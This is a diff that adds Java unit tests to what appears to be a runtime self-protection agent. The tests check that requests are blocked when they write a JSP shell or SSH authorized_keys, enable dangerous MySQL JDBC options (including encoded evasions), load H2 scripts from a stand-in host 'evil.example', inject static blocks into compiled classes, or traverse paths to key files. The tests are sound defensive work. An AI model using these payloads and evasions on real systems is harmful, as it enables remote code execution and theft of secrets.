@@ -1,6 +1,7 @@
 package io.ohmyrasp.agent.core;
 
 import static io.ohmyrasp.agent.core.Seen.assign;
+import static io.ohmyrasp.agent.core.Seen.compile;
 import static io.ohmyrasp.agent.core.Seen.connect;
 import static io.ohmyrasp.agent.core.Seen.create;
 import static io.ohmyrasp.agent.core.Seen.database;
@@ -663,6 +664,9 @@ class JudgeTest {
     void theRequestMayNotWriteAFileThatTheServerRuns() {
       write("/srv/webapps/shop/upload/3f2a.jsp").sends("filename", "shell.jsp").isBlocked(Choice.WRITE_RUNNABLE);
       write("/home/app/.ssh/authorized_keys").sends("query path", "/home/app/.ssh/authorized_keys").isBlocked(Choice.WRITE_RUNNABLE);
+      // Where the file goes tells more than what is in it.
+      String page = "<% out.print(Runtime.getRuntime().availableProcessors()); %>";
+      write("/srv/webapps/ROOT/shell.jsp", page).sends("path", "/shell.jsp/").sends("body", page).isBlocked(Choice.WRITE_RUNNABLE);
       write("/srv/webapps/shop/work/page_1.jsp").sends("query id", "1").writes("/work/page_", ".jsp").isAllowed();
       // A repository keeps it where no server looks.
       write("/data/repository/releases/shop/1.0/shop-1.0.war", Kept.NOT_KNOWN).sends("path", "/releases/shop/1.0/shop-1.0.war").isAllowed();
@@ -784,6 +788,31 @@ class JudgeTest {
           .writes("jdbc:mysql://").isBlocked(Choice.CHANGE_SETTINGS);
       database("jdbc:mysql://(host=h,port=3306,autoDeserialize=true)/d").sends("form host", "(host=h,port=3306,autoDeserialize=true)")
           .isBlocked(Choice.CHANGE_SETTINGS);
+    }
+
+    /** The program puts the options together out of names and values. */
+    @Test
+    void theRequestMayNotNameAnOption() {
+      for (String option : new String[] {"autoDeserialize", "allowLoadLocalInfile", "allowUrlInLocalInfile", "allowLocalInfile"}) {
+        database("jdbc:mysql://h:3306/d?" + option + "=true&useSSL=false").sends("body params", "{\"" + option + "\":\"true\",\"useSSL\":\"false\"}")
+            .writes("jdbc:mysql://%s:%s/%s").isBlocked(Choice.CHANGE_SETTINGS);
+        database("jdbc:mysql://h:3306/d?" + option + "=false").sends("body params", "{\"" + option + "\":\"false\"}").isAllowed();
+      }
+      // The form of the program has a field for it.
+      database("jdbc:mysql://h:3306/d?allowLoadLocalInfile=true").sends("form allowLoadLocalInfile", "true").writes("allowLoadLocalInfile").isAllowed();
+      database("jdbc:h2:mem:t;INIT=SET MODE MySQL").sends("query action", "init").isAllowed();
+    }
+
+    /** So that whoever looks for the name of an option in the address does not find it. */
+    @Test
+    void theDriverReadsItsAddressInItsOwnWay() {
+      for (String options : new String[] {"%61utoDeserialize=true", "autoDeserialize =true", "autoDeserialize=%74rue", "auto%44eserialize%20=%20true"}) {
+        database("jdbc:mysql://h:3306/d?" + options).sends("form options", options).isBlocked(Choice.CHANGE_SETTINGS);
+      }
+      for (String options : new String[] {"I\\NIT=RUNSCRIPT FROM 'http://evil.example/x.sql'", "INIT=RUN\\SCRIPT FROM 'http://evil.example/x.sql'"}) {
+        database("jdbc:h2:mem:t;" + options).sends("form options", options).isBlocked(Choice.LOAD_CODE);
+      }
+      database("jdbc:h2:file:C:\\data\\shop;MODE=MySQL").sends("form name", "shop").isAllowed();
     }
 
     @Test
@@ -993,6 +1022,18 @@ class JudgeTest {
       include("file:/work/app/conf/tld.xml", "jar:file:/work/lib/x.jar!/y.xml").sends("query q", "work").isAllowed();
     }
 
+    /** A test that fails prints the calls that led there, while a build compiles the classes in which they stand. */
+    @Test
+    void doNotWriteAClass() {
+      String source = "class Leaves {\n  List<String> of(String path) {\n    return client.getChildren(path).stream().filter(this::isLeaf).toList();\n  }\n}\n";
+      String trace = "java.lang.IllegalStateException: closed\n\tat org.example.Client.getChildren(Client.java:2364)\n\tat org.example.Leaves.of(Leaves.java:3)";
+      compile(source).sends("body", trace).isAllowed();
+      compile(source).sends("message", trace).byPeer().fromHere().isAllowed();
+      compile("class Total {\n  int of() {\n    return 1; } static { stop(); } int x() { return 1;\n  }\n}\n").sends("query sum", "1; } static { stop(); } int x() { return 1").isBlocked(Choice.WRITE_CODE);
+      compile("package jobs;\n\nclass Job { static { stop(); } }\n").sends("body source", "class Job { static { stop(); } }").isBlocked(Choice.WRITE_CODE);
+      compile("package jobs;\n\nclass Job { static { stop(); } }\n").sends("body source", "class Job { static { stop(); } }").byUser().isRecorded(Choice.WRITE_CODE);
+    }
+
     @Test
     void doNotChangeAQuery() {
       sql("select u.name_full from users u order by u.name_full").sends("query sort", "u.name").isAllowed();
@@ -1069,6 +1110,18 @@ class JudgeTest {
       load("ldap://10.0.0.5:1389/x").serving().isRecorded(Choice.LOAD_CODE);
       read("/srv/files/../../etc/shop/keys").serving().writes("/srv/files/").isRecorded(Choice.READ_PRIVATE);
       read("../../conf/app.yml").serving().isRecorded(Choice.READ_ELSEWHERE);
+    }
+
+    /** So that nobody hides behind very much else. */
+    @Test
+    void whoeverSentMoreThanIsKeptAnswersForIt() {
+      start("/opt/tools/bin/render", "7.svg").sends("body", "aaaaaaaa").isCut().isBlocked(Choice.START_PROGRAM);
+      load("ldap://10.0.0.5:1389/x").sends("body", "aaaaaaaa").isCut().isBlocked(Choice.LOAD_CODE);
+      read("../../conf/app.yml").sends("body", "aaaaaaaa").isCut().isBlocked(Choice.READ_ELSEWHERE);
+      start("/opt/tools/bin/render", "7.svg").sends("body", "aaaaaaaa").isCut().byUser().isAllowed();
+      start("/opt/tools/bin/render", "7.svg").sends("body", "aaaaaaaa").isCut().writes("/opt/tools/bin/render").isAllowed();
+      read("/srv/shop/themes/7/style.css").sends("body", "aaaaaaaa").isCut().isAllowed();
+      sql("select name from users where id = 7 or parent = 7").sends("body", "aaaaaaaa").isCut().isAllowed();
     }
 
     @Test
